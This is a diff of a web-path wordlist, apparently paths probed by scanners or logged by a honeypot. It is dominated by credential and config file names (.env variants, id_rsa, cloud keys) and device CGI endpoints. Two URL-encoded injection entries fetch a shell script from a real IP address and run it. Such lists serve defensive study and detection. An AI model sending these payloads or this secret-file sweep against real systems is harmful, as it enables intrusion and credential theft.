@@ -152,14 +152,14 @@ health
 .env.uat
 api
 id_rsa
+sh
 .npmrc
 .env.swp
-sh
 update
 v1
+HNAP1
 sftp.json
 wp-config.php.old
-HNAP1
 login.cgi
 .env.preprod
 .env.config
@@ -231,12 +231,13 @@ wp-config.php.orig
 .netrc
 app.php
 config.yaml
+diag_Form
 microsoft.exchange.ediscovery.exporttool.application
 pub
 weblogin.cgi
 .%65%6e%76
 cloud
-diag_Form
+register
 .eNv
 Pages
 authorized_keys
@@ -249,7 +250,6 @@ wp-config.bak
 .env.project
 local_settings.py
 moon
-register
 routes.ini
 www.zip
 authLogin.cgi
@@ -425,6 +425,7 @@ gcp-credentials.json
 index.cgi
 infophp.php
 owa
+setup.cgi
 users
 wp-config.txt
 .env.gcp
@@ -441,7 +442,6 @@ logfile
 main.yml
 production.db
 settings.env
-setup.cgi
 smtp.env
 sqlite.db
 sqlite3.db
@@ -455,6 +455,7 @@ administrator
 common%2ejs
 config%2ejson
 config%2ephp
+locale
 portal
 prelogin.esp
 swagger-ui.html
@@ -557,6 +558,7 @@ data.sql
 database.json
 database.sqlite3
 databases.yml
+dns-query
 favicon
 favicon-32x32.png
 fgt_lang
@@ -565,7 +567,6 @@ gradle.properties
 index.js.map
 leafmailer2.8
 local.settings.json
-locale
 manifest.json
 mftp
 next.config.js
@@ -650,7 +651,6 @@ claude.json
 connect.cgi
 database.php.bak
 dbconfig.php
-dns-query
 env%2ejs
 env.prod.js
 env.production.js
@@ -688,6 +688,7 @@ FileZilla.xml
 Helpdesk.woa
 README.md
 WebInterface
+admin.cgi
 api.env
 aws-exports.js
 aws-ses.json
@@ -697,6 +698,7 @@ bootstrap.yml
 bucket.env
 buckets
 challenge
+code
 compose.yaml
 config.bak
 confluenceservice-v2
@@ -718,10 +720,12 @@ installed.json
 ip.ifconfig.dpdns.org:443
 kylin
 login.js
+mainfunction.cgi
 manager
 mapi.a1net.online:443
 meta
 mysql.php
+nas_sharing.cgi
 nuxt.config.js
 onboarding
 phpversion.php
@@ -763,6 +767,7 @@ Telerik.Web.UI.WebResource.axd
 UI_String.js
 _next
 accessTokens.json
+account_mgr.cgi
 allversions
 api.ipify.org:443
 api_key.txt
@@ -780,7 +785,6 @@ cgiChkMasterPwd.exe
 check-version
 ckeditor.js
 class.api
-code
 collibra.properties
 componentutils
 conf
@@ -797,6 +801,8 @@ dataSources.xml
 db
 db.py
 development.log
+device.rsp
+doh
 error_log
 eventmanager
 example.env
@@ -834,7 +840,6 @@ luci
 magento_version
 mailgun.env
 miin
-nas_sharing.cgi
 nginx_status
 org.geoserver.web.AboutGeoServerPage
 packed-refs
@@ -850,6 +855,8 @@ production.env
 production.log
 prog.cgi
 putty.ppk
+pwn
+resolve
 rm-logo_small.png
 runtime-config.js
 s3cmd.ini
@@ -893,7 +900,6 @@ Thumbs.db
 __ENV.js
 __debug__
 _netrc
-admin.cgi
 adminer
 apiconfig.json
 app.config
@@ -942,7 +948,6 @@ launchSettings.json
 litellm_config.yaml
 mailjet.env
 main.pl
-mainfunction.cgi
 metadata
 netlify.toml
 node_modules
@@ -1046,6 +1051,7 @@ acme.json
 active-coins
 amlogin
 anonymous-cli-metrics.json
+apmcfgupload
 app.js.map
 app.zip
 application-local.yml
@@ -1073,6 +1079,7 @@ config%2einc%2ephp%2ebak
 config%2eyml
 config.codekit3
 context.xml
+create
 credentials.yaml
 current
 data
@@ -1082,9 +1089,7 @@ db_backup%2esql
 dbdump%2esql
 defaul1
 dev.secret.exs
-device.rsp
 device_service
-doh
 download.php
 dump.bak
 elfinder.min.css
@@ -1102,6 +1107,7 @@ execute-solution
 executions
 fastcgi.conf
 firebase.json
+forum
 get_access_token.json
 go.mod
 go.sum
@@ -1125,6 +1131,7 @@ lib
 libs.versions.toml
 live_env
 loader-wizard.php
+local
 local.properties
 localJob.php
 localhost.key
@@ -1166,7 +1173,6 @@ properties.ini
 pubspec.yaml
 redis.conf
 refs
-resolve
 robomongo.json
 s3.key
 s3.secret
@@ -1183,6 +1189,7 @@ serverless%2eyaml
 serverless%2eyml
 service-worker.js
 session
+set_prohibiting
 settings%2ephp
 settings%2epy
 settings.ini
@@ -1194,6 +1201,7 @@ sqlnet.log
 superset_config.py
 sw.js
 system.log
+systemCommand
 test.env
 token.json
 token_info.json
@@ -1275,7 +1283,6 @@ Pipfile
 __nextjs_action
 _dev
 _phpinfo.php
-account_mgr.cgi
 admin.jhtml
 adminpanel
 amplifyconfiguration.json
@@ -1357,6 +1364,7 @@ login_up.php
 mail.json
 main.html
 main.yaml
+manager_dev_ping_t
 manifest.webmanifest
 mcp.yaml
 mcp.yml
@@ -1447,6 +1455,7 @@ wwwroot.zip
 %2eenv%2edev
 %2eenv%2edevelopment
 %2egit
+%3b%77%67%65%74%20%2d%71%4f%20%2f%74%6d%70%2f%6c%20%68%74%74%70%3a%2f%2f%31%38%35%2e%32%34%32%2e%33%2e%31%30%33%2f%3b%73%68%20%2f%74%6d%70%2f%6c%3b
 %3bcd+%2Ftmp%3Brm+-rf+wget.sh%3Bwget+http%3A%2F%2F64.188.91.188%2Fwget.sh%3Bcurl+-O+http%3A%2F%2F64.188.91.188%2Fwget.sh%3Bsh+wget.sh+unknown4
 *%2ecgi
 *%2ejson
@@ -2081,6 +2090,7 @@ Cargo.lock
 Cargo.toml
 EnableMediaReplace.log
 FETCH_HEAD
+Factory.cgi
 Gemfile
 GetAuthMethods
 GetPhpInfo.php
@@ -2101,12 +2111,15 @@ S
 SENDGRID.ENV
 Script.ashx
 Search.cgi
+SetIPTVCfg
 SetRemoteAccessCfg
 SetupConfig.xml
+SolrSearch
 SyncServer.asmx
 Trace.axd
 ViewUserInfo.php
 WS_FTP.LOG
+WlanNetworkRpm.htm
 WriteFacMac
 [chunk-name]%2e[hash]%2ejs
 [id]
@@ -2258,6 +2271,7 @@ components
 compose.env
 composer.auth.json
 conf.env
+conf_mail.php
 config%2ebak
 config%2eenv
 config%2einc%2ephp
@@ -2432,6 +2446,7 @@ graph_realtime.php
 group_vars
 gui_config.js
 haproxy.cfg
+hax
 head
 heads
 hf_token.env
@@ -2528,6 +2543,7 @@ log.env
 log.log
 log4j.properties
 login_policies.env
+loginok.html
 logon.env
 logs.txt
 mail.env
@@ -2548,7 +2564,6 @@ main.shtml
 makecvs.php
 manage.py
 management
-manager_dev_ping_t
 mandrill_keys.env
 manifest.js
 mappings
@@ -2596,6 +2611,7 @@ options.py
 pa
 pantheon.upstream.yml
 parameters.yaml
+password_change.cgi
 payment.env
 payment_processor.env
 pbxapi
@@ -2652,6 +2668,7 @@ production.sphinx.conf
 proftpd.conf
 project.env
 project.properties
+protocol.csp
 protractor.conf.js
 proxy.php
 psalm.xml
@@ -2672,6 +2689,7 @@ readycloud_control.cgi
 recentservers.xml
 redis
 redoc
+refresh
 reminder.sh
 remote_agent.php
 repositories
@@ -2727,7 +2745,6 @@ ses.json
 session.env
 sessions
 setSysAdm
-set_prohibiting
 set_timezone
 sett
 settings.gradle
@@ -2772,6 +2789,7 @@ sslvpnclient
 stage.env
 staging.env.js
 staging.yml
+start
 start.jsp
 start.php
 start.shtml
@@ -2816,8 +2834,10 @@ testphp.php
 tests.yaml
 tests.yml
 testxx.php
+text-inline.vm
 threaddump
 time.php
+tmUnblock.cgi
 tmp.env
 touchlist_sync.cgi
 tox.ini
@@ -2828,6 +2848,7 @@ translate.bak
 translate.sql
 tunnel
 twenty
+ubus
 ui_config.properties
 update.sh
 updater.log
